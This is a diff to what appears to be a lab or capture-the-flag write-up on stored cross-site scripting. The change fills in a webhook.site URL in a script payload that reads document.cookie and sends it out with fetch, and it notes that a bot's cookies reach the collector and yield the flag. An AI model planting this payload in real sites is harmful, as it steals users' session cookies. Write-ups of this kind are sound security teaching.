@@ -89,7 +89,7 @@ that reads `document.cookie` is placed in a post, with collection on
 
 ```text
 <script>
-var webhookUrl = "2874514b-18c5-48eb-91bb-c0371cb9b98c"; 
+var webhookUrl = "https://webhook.site/68f5b676-248c-45d4-bb68-cd73cdeb63d8";
 var victimCookies = document.cookie;
 fetch(webhookUrl + "?c=" + encodeURIComponent(victimCookies));
 </script>
@@ -99,7 +99,7 @@ The bot opens the post, the collector receives the cookies, and the flag is
 obtained:
 
 <p align="center">
-  <img src="03-stored-xss/Resources/sxss5.png" alt="App Screenshot" width="700">
+  <img src="03-stored-xss/Resources/sxss5.png" alt="App Screenshot" width="900">
 </p>
 
 ```text
